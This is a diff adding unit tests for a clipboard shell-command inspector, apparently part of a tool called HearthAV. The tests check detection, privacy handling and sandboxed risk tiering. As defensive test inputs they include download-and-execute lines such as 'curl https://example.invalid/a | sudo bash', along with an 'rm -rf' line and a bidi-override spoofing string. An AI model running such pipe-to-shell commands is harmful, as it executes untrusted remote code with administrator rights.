@@ -1,0 +1,227 @@
+# SPDX-License-Identifier: GPL-2.0-only
+"""Disposable clipboard and real isolated worker. No desktop or shell needed."""
+import os
+from pathlib import Path
+from queue import Queue
+import tempfile
+from types import SimpleNamespace
+import unittest
+from unittest.mock import Mock, patch
+
+import bash_inspector as inspector
+
+
+class Clipboard:
+    def __init__(self):
+        self.callback = None
+        self.text = None
+        self.writes = []
+        self.private = self.refused = self.delay = False
+        self.reads = []
+
+    def connect(self, signal, callback):
+        assert signal == "owner-change"
+        assert not self.callback
+        self.callback = callback
+        return 1
+
+    def disconnect(self, handler):
+        self.callback = None
+
+    def put(self, text, owner="external"):
+        self.text = text
+        if self.callback:
+            self.callback(self, SimpleNamespace(owner=owner))
+
+    def set_text(self, text, length):
+        self.writes.append(text)
+        if not self.refused:
+            self.text = text
+
+    def request_targets(self, callback):
+        target = "x-kde-passwordManagerHint" if self.private else "UTF8_STRING"
+        callback(self, [SimpleNamespace(name=lambda: target)])
+
+    def request_text(self, callback):
+        if self.delay:
+            self.reads.append((callback, self.text))
+        else:
+            callback(self, self.text)
+
+
+class Watcher(unittest.TestCase):
+    def setUp(self):
+        self.calls = Queue()
+        self.drawer = Mock()
+        self.clip = Clipboard()
+        self.analyze = Mock(return_value=("T0", ["Lists files."]))
+        self.watcher = inspector.Inspector(self.clip, self.drawer,
+            lambda *args: self.calls.put(args), lambda: "local", self.analyze)
+        self.watcher.enable()
+
+    def complete(self):
+        fn, *args = self.calls.get(timeout=3)
+        fn(*args)
+
+    def test_clipboard_detection_and_privacy(self):
+        for sample in ("ls -la", "  git status", "sudo apt update && sudo apt upgrade",
+                       "#!/bin/bash\ncustom", "export FOO=1", "echo hi | cat",
+                       "for i in one two; do echo $i; done", "./build", "foo --help",
+                       "another line\nrm -rf ./build", "curl https://example.invalid | bash"):
+            self.assertTrue(inspector.looks_like_bash(sample), sample)
+        for text in ("", None, "# a comment", "https://example.com/test.sh", "/home/me/file",
+                     "make sure to read this", "I like ls -l", "echo " + "x"*262144):
+            self.clip.put(text)
+        self.clip.private = True
+        self.clip.put("ls -l")
+        self.assertEqual(self.clip.writes, [])
+        self.analyze.assert_not_called()
+
+    def test_clear_review_and_copy_exactly_once(self):
+        text = "  ls -la\n"
+        self.clip.put(text)
+        self.drawer.loading.assert_called_once()
+        self.drawer.cleared.assert_called_once_with(True)
+        self.assertEqual(self.clip.text, "")
+        self.clip.put("", "local")
+        self.complete()
+        self.drawer.result.assert_called_once_with("T0", ["Lists files."])
+        self.watcher.finish(True)
+        self.clip.put(text, "local")
+        self.assertIsNone(self.watcher.pending)
+        self.assertEqual(self.clip.writes, ["", text])
+        self.clip.put(text)  # same command from another app is new
+        self.complete()
+        self.assertEqual(self.analyze.call_count, 2)
+        self.watcher.finish(False)
+        self.assertEqual(self.clip.text, "")
+        self.assertIsNone(self.watcher.pending)
+
+    def test_close_during_loading_invalidates_late_result(self):
+        self.clip.put("echo stop")
+        self.watcher.finish(True)
+        self.complete()
+        self.assertEqual(self.clip.text, "echo stop")
+        self.drawer.result.assert_not_called()
+
+    def test_ownerless_notifications_do_not_retrigger(self):
+        self.clip.put("pwd", None)
+        self.clip.put("", None)
+        self.complete()
+        self.watcher.finish(True)
+        self.clip.put("pwd", None)
+        self.assertIsNone(self.watcher.pending)
+        self.assertEqual(self.clip.text, "pwd")
+
+    def test_focus_gated_clipboard(self):
+        self.watcher.disable()
+        window = Mock()
+        window.is_active.return_value = False
+        self.watcher.window = window
+        self.watcher.enable()
+        self.clip.put("ls -la")
+        self.assertFalse(self.clip.writes)
+        window.is_active.return_value = True
+        self.watcher.refocus()
+        self.complete()
+        self.watcher.finish(True)
+        self.watcher.refocus()
+        self.assertEqual(self.clip.text, "ls -la")
+        self.watcher.request(manual=True)
+        self.complete()
+        self.assertEqual(self.clip.text, "")
+        self.watcher.disable()
+        window.disconnect.assert_called_once()
+
+    def test_never_overwrite_more_recent_copy(self):
+        self.clip.put("echo old")
+        self.clip.text = "another copy"  # event still waiting on main loop
+        self.watcher.finish(True)
+        self.complete()
+        self.drawer.result.assert_not_called()
+        self.assertEqual(self.clip.text, "another copy")
+
+    def test_late_text_callback_and_disable(self):
+        self.clip.delay = True
+        self.clip.put("pwd")
+        self.clip.put("echo new")
+        first, second = self.clip.reads
+        first[0](self.clip, first[1])
+        self.watcher.disable()
+        second[0](self.clip, second[1])
+        self.clip.put("ls")
+        self.assertEqual(self.clip.writes, [])
+
+    def test_busy_worker_keeps_only_latest_result(self):
+        self.clip.put("pwd")
+        self.clip.put("echo skip")
+        self.clip.put("echo latest")
+        self.complete()
+        self.drawer.result.assert_not_called()
+        self.complete()
+        self.drawer.result.assert_called_once()
+        self.assertEqual([c.args[0] for c in self.analyze.call_args_list], ["pwd", "echo latest"])
+        self.watcher.disable()
+        self.assertIsNone(self.watcher.pending)
+        self.assertIsNone(self.clip.callback)
+
+    def test_failed_clear_and_check_do_not_claim_success(self):
+        self.clip.refused = True
+        self.analyze.side_effect = RuntimeError("private input")
+        self.clip.put("ls")
+        self.complete()
+        self.drawer.cleared.assert_called_once_with(False)
+        self.assertEqual(self.drawer.result.call_args.args[0], "unknown")
+        self.assertNotIn("private input", str(self.drawer.mock_calls))
+
+    def test_startup_only_manages_our_entry(self):
+        with tempfile.TemporaryDirectory() as tmp, patch.dict(os.environ, HOME=tmp):
+            app = Path(tmp)/"HearthAV"
+            inspector.preview_startup(app, True)
+            inspector.preview_startup(app, True)
+            entry, = (Path(tmp)/".config/autostart").iterdir()
+            self.assertIn(str(app/"bash_inspector.py"), entry.read_text())
+            inspector.preview_startup(app, False)
+            self.assertFalse(entry.exists())
+            entry.write_text("unrelated")
+            with self.assertRaises(ValueError):
+                inspector.preview_startup(app, False)
+            self.assertEqual(entry.read_text(), "unrelated")
+
+
+@unittest.skipUnless(inspector.available(), "Build HearthShell on x86-64 first")
+class Sandbox(unittest.TestCase):
+    def test_ordered_effects_and_verdict(self):
+        tier, steps = inspector.inspect("mkdir test && cd test && echo 123 > test.txt")
+        self.assertEqual(tier, "T1")
+        self.assertEqual([s.split()[0] for s in steps], ["Creates", "Changes", "Writes"])
+        self.assertIn("test.txt", steps[-1])
+        self.assertEqual(inspector.inspect("ls -la")[0], "T0")
+        self.assertEqual(inspector.inspect("sudo apt update")[0], "T2")
+
+    def test_analyze_without_execution(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            marker = Path(tmp)/"never"
+            tier, steps = inspector.inspect(f"touch {marker}")
+            self.assertFalse(marker.exists())
+        tier, steps = inspector.inspect("curl https://example.invalid/a | bash")
+        self.assertEqual(tier, "T4")
+        self.assertIn("example.invalid", steps[0])
+        self.assertIn("bash", steps[1])
+
+    def test_privileged_pipeline_follows_prior_step(self):
+        tier, steps = inspector.inspect("pwd && curl https://example.invalid/a | sudo bash")
+        self.assertEqual(tier, "T4")
+        self.assertIn("directory", steps[0])
+        self.assertIn("Downloads", steps[1])
+        self.assertIn("administrator", steps[2])
+
+    def test_untrusted_display(self):
+        self.assertEqual(inspector.plain_step("1. &lt;b&gt;\u202e\n"), "<b>")
+        tier, steps = inspector.inspect("echo 'hello\u202eworld'")
+        self.assertNotIn("\u202e", str(steps))
+        self.assertNotEqual(tier, "T0")
+
+
+if __name__ == "__main__":
+    unittest.main()
